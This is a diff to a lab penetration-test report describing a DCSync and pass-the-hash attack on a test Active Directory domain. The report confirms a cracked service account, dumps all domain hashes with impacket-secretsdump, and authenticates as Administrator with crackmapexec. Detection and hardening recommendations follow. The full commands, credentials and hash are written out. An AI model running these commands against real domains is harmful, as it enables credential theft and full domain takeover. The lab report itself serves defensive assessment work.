@@ -1,10 +1,11 @@
-=== Scenario 5: Pass-the-Hash ===
+=== Scenario 5: DCSync & Pass-the-Hash ===
 Date: 2026-06-12
-Objective: Authenticate to DC01 using NTLM hash without knowing the password
+Objective: Use a compromised service account's Domain Admin rights to dump domain credentials via replication (DCSync), then authenticate as Administrator using the extracted NTLM hash
 
 Target Information:
 - Domain: lab.local
 - DC: DC01 (192.168.161.10)
+- Compromised Account: sqlsvc (Domain Admin, cracked in Scenario 4)
 - Target Account: Administrator
 
 Attack Platform:
@@ -12,28 +13,38 @@ Attack Platform:
 - OS: Kali Linux
 - Tools: impacket-secretsdump, crackmapexec
 
-Phase 1: Hash Extraction
-- Command: impacket-secretsdump lab.local/Administrator:'P@ssword-'@192.168.161.10
-- Result: All NTLM hashes dumped successfully
+Phase 1: Confirm Access
+- Command: crackmapexec smb 192.168.161.10 -u sqlsvc -p 'Password@123'
+- Result: Pwn3d! - sqlsvc credentials (cracked in Scenario 4) confirmed valid, sqlsvc is a Domain Admin
+
+Phase 2: DCSync — Hash Extraction via Replication
+- Command: impacket-secretsdump lab.local/sqlsvc:'Password@123'@192.168.161.10
+- Technique: T1003.006 — OS Credential Dumping via DRSUAPI replication (DCSync)
+- Result: All NTLM hashes dumped successfully using sqlsvc's Domain Admin replication rights
 - Hashes obtained: Administrator, jsmith, sjones, mbrown, sqlsvc
 
-Phase 2: Pass-the-Hash
+Phase 3: Pass-the-Hash
 - Command: crackmapexec smb 192.168.161.10 -u Administrator -H 6d8d01bbcbb00761c0091eb2a22799c0
-- Result: Pwn3d! - Successfully authenticated to DC01
+- Result: Pwn3d! - Successfully authenticated to DC01 using Administrator's hash
 
 === Summary ===
 Status: SUCCESS
-- All domain hashes extracted
+- sqlsvc's Domain Admin rights abused to dump all domain hashes via DCSync
+- All domain hashes extracted without touching disk or LSASS
 - Administrator authenticated using hash only
 - Full domain compromise achieved
 
 Key Findings:
-1. NTLM hashes allow authentication without password
-2. Once hash is obtained, password change is not enough
-3. All domain machines vulnerable to same attack
+1. A single over-privileged service account enables full domain compromise
+2. DCSync requires no malware or disk access — only replication rights
+3. NTLM hashes allow authentication without password
+4. Once hash is obtained, password change is not enough
+5. All domain machines vulnerable to same attack
 
 Recommendations:
+- Remove service accounts from Domain Admins; use least-privilege delegation
+- Restrict replication rights (Get-Changes / Get-Changes-All) to Domain Controllers only
 - Enable Protected Users Security Group
 - Enable Credential Guard on Windows
-- Monitor Event ID 4624 (Logon) and 4648 in SIEM
+- Monitor Event ID 4624 (Logon), 4648, and 4662 (replication rights) in SIEM
 - Implement Least Privilege for all accounts
